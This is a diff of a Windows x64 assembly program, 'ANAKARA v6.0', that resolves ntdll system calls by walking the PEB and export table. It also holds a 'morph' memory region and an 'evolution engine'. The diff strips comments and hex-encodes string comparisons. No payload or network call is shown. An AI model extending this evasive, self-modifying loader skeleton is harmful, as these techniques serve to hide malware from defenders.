@@ -1,7 +1,4 @@
-; ANAKARA v6.0 Unified Native Binary v2 - FIXED
-; nasm -f win64 anakara_unified.asm -o anakara_core.obj
-; GoLink.exe /entry anakara_main /console /o anakara_core.exe anakara_core.obj
-
+; ANAKARA v6.0 Unified v3
 bits 64
 default rel
 
@@ -23,7 +20,6 @@ section .rdata readonly align=16
     s_notask:   db 'ANAKARA v6.0 Idle',13,10,0
     s_AllocVM:  db 'NtAllocateVirtualMemory',0
     s_QryTime:  db 'NtQuerySystemTime',0
-
     align 16
     sha_k:
         dd 0x428a2f98
@@ -90,7 +86,6 @@ section .rdata readonly align=16
         dd 0xa4506ceb
         dd 0xbef9a3f7
         dd 0xc67178f2
-
     sha_h0:
         dd 0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a
         dd 0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19
@@ -98,7 +93,6 @@ section .rdata readonly align=16
 section .data readwrite align=16
     pAllocVM:   dq 0
     pQryTime:   dq 0
-    hStd:       dq 0
     cyc_cnt:    dd 0
     last_hb:    dq 0
     morph_ptr:  dq 0
@@ -128,7 +122,6 @@ anakara_main:
     call Resolv
     test eax, eax
     jnz .die
-    ; Morph region is now in .bss (no runtime alloc needed for bootstrap)
     lea rax, [morph_mem]
     mov [morph_ptr], rax
 .lp:
@@ -148,7 +141,6 @@ anakara_main:
     pop rbx
     ret
 
-; === PEB WALK SYSCALL RESOLUTION ===
 Resolv:
     push rbx
     push rsi
@@ -165,10 +157,10 @@ Resolv:
     test rax, rax
     jz .fn
     movzx ecx, word [rax]
-    cmp cl, 'n'
+    cmp cl, 0x6e
     jne .fn
     movzx ecx, word [rax+2]
-    cmp cl, 't'
+    cmp cl, 0x74
     jne .fn
     mov rbx, [rsi+0x20]
     lea rcx, [s_AllocVM]
@@ -191,8 +183,6 @@ Resolv:
     pop rbx
     ret
 
-; === EXPORT TABLE RESOLVER ===
-; RCX=func_name(ASCII), RDX=module_base -> RAX=address
 RExp:
     push rbx
     push rsi
@@ -252,7 +242,6 @@ RExp:
     pop rbx
     ret
 
-; === HEARTBEAT CHECK ===
 ChkHB:
     mov rax, [pQryTime]
     test rax, rax
@@ -273,7 +262,6 @@ ChkHB:
 .hs:
     ret
 
-; === EVOLUTION ENGINE ===
 EvoRun:
     push rbx
     push rsi
@@ -327,10 +315,9 @@ EvoRun:
     xor eax, eax
     ret
 
-; === STUBS (expandable) ===
 Prn:
     ret
 Slp:
     ret
 
-; END ANAKARA v6.0 UNIFIED v2
+; END
